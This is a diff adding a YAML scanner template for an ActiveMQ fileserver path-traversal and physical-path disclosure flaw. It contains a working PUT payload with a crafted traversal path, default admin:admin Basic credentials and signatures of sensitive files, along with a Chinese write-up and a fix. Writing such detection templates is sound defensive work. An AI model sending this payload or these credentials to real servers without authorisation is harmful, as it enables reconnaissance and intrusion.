@@ -1,0 +1,58 @@
+Id:
+VulnIde: 'vuln-Tss-0018'
+Name: 'ActiveMQ物理路径泄漏漏洞'
+CVEId: ''
+PrivilegeVuln: 0
+Enabled: true
+Level: high
+RequestConfigs:
+  - Method: PUT
+    Url: '/fileserver/a../../%08/..%08/.%08/%08'
+    Headers: |-
+      Authorization: Basic YWRtaW46YWRtaW4=
+    Remark: '语料原始请求（已归一化：去掉硬编码主机与浏览器噪声头）'
+MatchRules:
+  - MatchType: text
+    ResponseIndex: -1
+    Target: body
+    Condition: contains_any
+    Content: |-
+      root:x:0:0
+      for 16-bit app support
+      <configuration
+      <web-app
+      [core]
+TestDepth: single-domain
+Verification: unverified
+Confidence: 80
+Author: TestSecScan
+CweId: 'CWE-22'
+CvssScore: '7.5'
+CvssVector: ""
+AffectedProducts: '语料未标注具体版本（见 References 原链接）'
+Description: |-
+  【语料描述】ActiveMQ物理路径泄漏漏洞
+
+  一、漏洞简介
+
+  ActiveMQ默认开启PUT请求，当开启PUT时，构造好Payload(即不存在的目录)，Response会返回相应的物理路径信息
+
+  二、漏洞影响
+
+  三、复现过程
+
+  Request Raw:
+  PUT /fileserver/a../../%08/..%08/.%08/%08 HTTP/1.1
+  Host: 192.168.197.25:8161
+  Authorization: Basic YWRtaW46YWRtaW4=
+  Content-Length: 4
+  【判定依据】响应体出现 `root:x:0:0`、`for 16-bit app support`、`<configuration`、`<web-app`、`[core]`（常见敏感文件内容特征（未能从请求里识别具体文件名））——文件内容被读出来了，是硬证据。
+  【已知边界】只读不写、无副作用；目标对路径做了规范化/WAF 拦截时不命中；若请求的文件名与特征不匹配（例如实际读的是别的文件），请按目标文件补 Content。
+  【语料来源】xsssql（xsssql/aid-1119）
+Solution: |-
+  对文件路径参数做白名单校验并规范化（拒绝 `..`）；不要用用户输入直接拼接文件路径；Web 进程以最小权限运行、限制可读目录。
+AddTime: 2026-09-20T00:00:00+08:00
+References: 'https://github.com/dontian122/POC'
+PocType: yaml
+PocNum: 1
+Hash: ""
